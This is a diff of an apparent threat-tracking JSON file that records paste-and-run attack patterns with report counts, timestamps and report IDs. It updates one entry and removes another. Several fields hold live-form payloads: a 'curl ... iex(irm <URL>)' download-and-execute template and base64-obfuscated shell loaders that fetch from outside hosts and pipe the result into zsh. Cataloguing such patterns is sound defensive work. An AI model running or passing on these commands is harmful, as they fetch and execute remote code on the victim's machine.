@@ -837,11 +837,10 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 16,
-    "FirstSeen": "2026-12-08T08:53:42.210000+00:00",
+    "ReportCount": 15,
+    "FirstSeen": "2026-12-08T09:20:01.552000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxegplz005im0oml37l3lxco",
       "cmxehngmv05sm0oml3psqwtb3",
       "cmxelnih405ts0omlh53xfnp8",
       "cmxge2fk8033c0omln3w22wvp",
@@ -1327,19 +1326,6 @@
     ],
     "PayloadExamples": [
       "_c71b=e025e051f5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wLzEzNWZkN2QzOTAwZTIwOTUxZGIyMDMxMGYyM2Q3MThkMTk3NWUyMTFmNTQwYjUyNDZmNjQwYzMzYjQxMTlmMDInKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "_c84f=3fea6ded679e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8zYTRiMTlmMGI1NDIzZjQ5NGMxMDc5MTUyOGVlNDIyOTBjODE1MDhkZGM2MDg1NzY0MGQyNGI5NjJhZjFiZTMzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T08:51:25.786000+00:00",
-    "LastSeen": "2026-12-08T08:51:25.786000+00:00",
-    "ReportIds": [
-      "cmxegmop305i30oml7lhx21cy"
-    ],
-    "PayloadExamples": [
-      "_c84f=3fea6ded679e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8zYTRiMTlmMGI1NDIzZjQ5NGMxMDc5MTUyOGVlNDIyOTBjODE1MDhkZGM2MDg1NzY0MGQyNGI5NjJhZjFiZTMzJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
     ]
   },
   {
